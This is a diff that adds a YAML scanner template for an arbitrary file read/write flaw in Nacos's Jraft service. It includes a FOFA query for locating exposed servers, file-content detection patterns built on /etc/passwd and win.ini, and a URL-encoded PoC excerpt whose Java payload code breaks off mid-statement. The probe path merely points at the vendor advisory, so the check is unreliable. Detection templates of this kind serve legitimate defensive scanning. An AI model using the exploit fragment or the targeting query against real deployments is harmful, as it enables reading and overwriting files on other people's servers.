@@ -1,0 +1,114 @@
+Id:
+VulnIde: 'vuln-Tss-7418'
+Name: 'K41-1开源-Nacos-任意文件读取'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/blog/announcement-nacos-security-problem-file/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】K41-1开源-Nacos-任意文件读取
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EK41-1开源-Nacos-任意文件读取%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3E在Nacos<=2.4.0.1版本中集群模式启动下存在名为naming_persistent_service的Group，该Group所使用的Processor为com.alibaba.nacos.naming.consistency.persistent.impl.PersistentServiceProcessor类型Processor，在进行处理过程中会触发其父类onApply或onRequest方法,这两个方法会分别造成任意文件写入删除和任意文件读取%3C/p%3E
+  %3Cp%3E官方社区公告：https://nacos.io/blog/announcement-nacos-security-problem-file/%3C/p%3E
+  %3Cp%3E漏洞出现在Jraft服务（默认值7848）%3C/p%3E
+  %3Ch3%3Efofa语法：%3C/h3%3E
+  %3Cp%3Etitle="Nacos"%3C/p%3E
+  %3Ch3%3E漏洞复现：%3C/h3%3E
+  %3Cp%3E任意文件写入%3Cbr%3E
+  payload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epublic static void send(String addr, byte[] payload) throws Exception { 
+   Configuration conf = new Configuration(); 
+   conf.parse(addr); 
+   RouteTable.getInstance().updateConfiguration("nacos", conf); 
+   CliClientServiceImpl cliClientService = new CliClientServiceImpl(); 
+   cliClientService.init(new CliOptions()); 
+   RouteTable.getInstance().refreshLeader(cliClientService, "nacos", 1000).isOk(); 
+   PeerId leader = PeerId.parsePeer(addr); 
+   Field parserClasses = cliClientService.getRpcClient().getClass().getDeclaredField("parserClasses"); 
+   parserClasses.setAccessible(true); 
+   ConcurrentHashMap map =
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-18842）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=118842
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: K41-1开源-Nacos-任意文件读取
+    Description: |
+      【语料描述】K41-1开源-Nacos-任意文件读取
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EK41-1开源-Nacos-任意文件读取%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3E在Nacos<=2.4.0.1版本中集群模式启动下存在名为naming_persistent_service的Group，该Group所使用的Processor为com.alibaba.nacos.naming.consistency.persistent.impl.PersistentServiceProcessor类型Processor，在进行处理过程中会触发其父类onApply或onRequest方法,这两个方法会分别造成任意文件写入删除和任意文件读取%3C/p%3E
+      %3Cp%3E官方社区公告：https://nacos.io/blog/announcement-nacos-security-problem-file/%3C/p%3E
+      %3Cp%3E漏洞出现在Jraft服务（默认值7848）%3C/p%3E
+      %3Ch3%3Efofa语法：%3C/h3%3E
+      %3Cp%3Etitle="Nacos"%3C/p%3E
+      %3Ch3%3E漏洞复现：%3C/h3%3E
+      %3Cp%3E任意文件写入%3Cbr%3E
+      payload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epublic static void send(String addr, byte[] payload) throws Exception { 
+       Configuration conf = new Configuration(); 
+       conf.parse(addr); 
+       RouteTable.getInstance().updateConfiguration("nacos", conf); 
+       CliClientServiceImpl cliClientService = new CliClientServiceImpl(); 
+       cliClientService.init(new CliOptions()); 
+       RouteTable.getInstance().refreshLeader(cliClientService, "nacos", 1000).isOk(); 
+       PeerId leader = PeerId.parsePeer(addr); 
+       Field parserClasses = cliClientService.getRpcClient().getClass().getDeclaredField("parserClasses"); 
+       parserClasses.setAccessible(true); 
+       ConcurrentHashMap map =
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-18842）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-18842)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-18842). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
